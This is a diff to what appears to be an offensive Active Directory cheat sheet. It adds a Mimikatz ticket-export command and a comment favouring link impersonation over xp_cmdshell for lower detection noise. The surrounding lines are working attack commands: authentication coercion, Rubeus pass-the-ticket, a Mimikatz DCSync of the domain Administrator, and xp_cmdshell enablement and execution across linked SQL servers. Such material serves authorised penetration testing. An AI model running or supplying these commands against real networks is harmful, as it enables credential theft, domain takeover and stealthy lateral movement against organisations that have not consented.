@@ -142,8 +142,9 @@ coercer coerce -l <UNCONSTRAINED_SERVER_FQDN> -t <TARGET_DC_FQDN> -u '<USERNAME>
 ```
 
 ```cmd
-:: 4. Import captured TGT and DCSync the target forest
+:: 4. Import captured TGT (Rubeus or Mimikatz) and DCSync the target forest
 Rubeus.exe ptt /ticket:<BASE64_KIRBI>
+mimikatz.exe "sekurlsa::tickets /export" exit
 mimikatz.exe "lsadump::dcsync /domain:<TARGET_DOMAIN> /user:Administrator" exit
 ```
 
@@ -224,7 +225,7 @@ Get-SQLInstanceDomain -DomainController <TARGET_DC_FQDN> -Username '<TARGET_DOMA
 Get-SQLServerLink -Instance '<SOURCE_SQL_FQDN>' -Verbose
 Get-SQLServerLinkCrawl -Instance '<SOURCE_SQL_FQDN>' -Verbose
 
-# Execute commands across the linked server chain
+# Execute commands across the linked server chain (prefer EXECUTE AS / link impersonation over xp_cmdshell where possible for lower noise)
 Get-SQLServerLinkCrawl -Instance '<SOURCE_SQL_FQDN>' -Query "exec master..xp_cmdshell 'whoami'"
 Get-SQLServerLinkCrawl -Instance '<SOURCE_SQL_FQDN>' -Query "EXECUTE('sp_configure ''xp_cmdshell'',1;reconfigure') AT [<TARGET_SQL_FQDN>]"
 Get-SQLServerLinkCrawl -Instance '<SOURCE_SQL_FQDN>' -Query "EXECUTE('exec master..xp_cmdshell ''whoami''') AT [<TARGET_SQL_FQDN>]"
